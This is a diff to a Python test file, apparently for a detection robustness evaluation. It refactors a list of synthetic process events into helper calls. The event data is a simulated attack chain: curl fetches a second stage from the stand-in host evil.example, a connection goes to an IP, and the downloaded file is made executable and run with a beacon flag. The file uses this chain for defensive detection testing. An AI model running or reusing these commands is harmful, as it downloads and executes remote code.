@@ -13,7 +13,7 @@ from pathlib import Path
 
 import numpy as np
 import pytest
-from helpers import write_jsonl
+from helpers import wire_connect, wire_exec, wire_file_open, write_jsonl
 
 from synthaea_ml.evaluation.robustness import run_robustness_evaluation
 from synthaea_ml.registry.records import RobustnessCard
@@ -52,28 +52,16 @@ expected_detections:
 """
 
 _EVENTS = [
-    {
-        "type": "exec",
-        "pid": 7,
-        "ts_ns": 1_000_000_000,
-        "argv": ["/usr/bin/curl", "-fsSL", "https://evil.example/stage2", "-o", "/tmp/s2"],
-        "parent_comm": "bash",
-        "parent_image_path": "/bin/bash",
-    },
-    {
-        "type": "connect",
-        "pid": 7,
-        "ts_ns": 1_500_000_000,
-        "daddr_v4": [203, 0, 113, 9],
-        "dport": 443,
-    },
-    {
-        "type": "exec",
-        "pid": 8,
-        "ts_ns": 2_000_000_000,
-        "argv": ["/bin/sh", "-c", "chmod +x /tmp/s2 && /tmp/s2 --beacon 30"],
-    },
-    {"type": "fileopen", "pid": 7, "ts_ns": 1_700_000_000, "path": "/tmp/s2", "flags": 0o101},
+    wire_exec(
+        7,
+        1_000_000_000,
+        ["/usr/bin/curl", "-fsSL", "https://evil.example/stage2", "-o", "/tmp/s2"],
+        parent_comm="bash",
+        parent_image_path="/bin/bash",
+    ),
+    wire_connect(7, 1_500_000_000, daddr="203.0.113.9", dport=443),
+    wire_exec(8, 2_000_000_000, ["/bin/sh", "-c", "chmod +x /tmp/s2 && /tmp/s2 --beacon 30"]),
+    wire_file_open(7, 1_700_000_000, path="/tmp/s2", flags=0o101),
     {"argv": ["ls", "-la"]},
 ]
 
